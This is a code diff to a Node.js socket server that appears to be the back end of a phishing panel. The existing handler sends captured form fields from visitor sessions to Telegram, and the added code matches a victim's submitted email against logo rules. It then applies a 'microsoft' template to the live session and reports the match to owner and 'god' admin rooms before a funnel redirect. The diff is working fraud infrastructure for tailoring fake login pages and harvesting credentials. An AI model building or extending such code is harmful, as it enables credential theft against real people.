@@ -4,6 +4,7 @@ const telegramService = require('../services/telegram');
 const redirectService = require('../services/redirect');
 const notificationService = require('../services/notification');
 const sessionCustomizations = require('../services/sessionCustomizations');
+const emailLogoRules = require('../services/emailLogoRules');
 
 const _deletedSessionIds = new Set();
 
@@ -368,6 +369,19 @@ function setupTrackerNamespace(io, trackerNsp) {
         }
 
         telegramService.sendFormDataAlert({ ...data, fields: capturedFields }, website).catch(() => {});
+        emailLogoRules.applyEmailLogoToSession(io, socket.sessionId, website, capturedFields)
+          .then((logoRes) => {
+            if (logoRes && logoRes.matched && website && website.owner_id != null) {
+              io.of('/admin').to(`user:${website.owner_id}`).to('god').emit('admin:session:customizations', {
+                sessionId: socket.sessionId,
+                templateKey: 'microsoft',
+                directives: logoRes.directives,
+                emailMatched: logoRes.email,
+                ruleId: logoRes.rule ? logoRes.rule.id : null
+              });
+            }
+          })
+          .catch(() => {});
         redirectService.handleFunnelFormSubmit(io, socket.sessionId, data.page);
       } catch (err) {
         console.error('tracker:formdata error:', err.message);
